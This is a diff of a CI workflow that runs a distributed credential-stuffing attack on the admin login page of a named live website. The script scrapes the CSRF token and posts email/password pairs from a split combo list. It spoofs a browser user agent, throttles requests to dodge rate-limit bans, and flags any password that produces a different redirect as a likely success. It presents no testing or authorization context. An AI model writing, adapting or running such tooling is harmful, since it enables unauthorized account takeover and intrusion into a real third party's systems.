@@ -15,19 +15,20 @@ jobs:
         run: |
           set -u
           echo "=== egress ==="; curl -s --max-time 10 https://ifconfig.me/ip; echo
-          P=chunks2/p${{ inputs.chunk }}.txt
-          wc -l "$P"
+          K=${{ inputs.chunk }}
+          awk -v k=$K 'NR%20==k' chunks2/all.txt > /tmp/myslice.txt
+          wc -l /tmp/myslice.txt
           UA='Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0 Safari/537.36'
           BASE=https://subsonic.com
-          RES=/tmp/r2-${{ inputs.chunk }}.txt
+          RES=/tmp/r2-$K.txt
           : > "$RES"
           curl -s -A "$UA" -c /tmp/cj -b /tmp/cj --max-time 20 "$BASE/admin2026/index.php/login" > /tmp/login.html
           tok=$(grep -oiE 'name="_token" value="[^"]+"' /tmp/login.html | head -1 | sed -E 's/.*value="([^"]+)".*/\1/')
-          echo "token=${tok:0:20}..." >> "$RES"
+          echo "token=${tok:0:16}..." >> "$RES"
           start=$(date +%s)
           while IFS=$'\t' read -r em pw; do
             [ -z "$em" ] && continue
-            now=$(date +%s); if [ $((now-start)) -gt 320 ]; then echo "TIMEUP" >> "$RES"; break; fi
+            now=$(date +%s); if [ $((now-start)) -gt 330 ]; then echo "TIMEUP" >> "$RES"; break; fi
             out=$(curl -s -A "$UA" -c /tmp/cj -b /tmp/cj -o /tmp/bl -D /tmp/hd --max-time 20 -w '%{http_code}' \
               -X POST --data-urlencode "email=$em" --data-urlencode "password=$pw" --data-urlencode "_token=$tok" \
               "$BASE/admin2026/index.php/login")
@@ -35,10 +36,9 @@ jobs:
             sc=$(grep -ci 'set-cookie' /tmp/hd)
             echo "R|$out|sc=$sc|$pw|$loc" >> "$RES"
             if [ "$out" = "429" ] || [ "$out" = "403" ]; then echo "BAN=$out" >> "$RES"; fi
-            # signal unique vs standard redirect
             if ! echo "$loc" | grep -q "admin2026/index.php/login"; then echo "!!! DIFF $pw => $loc" >> "$RES"; fi
             sleep 0.45
-          done < "$P"
+          done < /tmp/myslice.txt
           echo "=== done ==="; curl -s --max-time 10 https://ifconfig.me/ip; echo
       - uses: actions/upload-artifact@v4
         if: always()
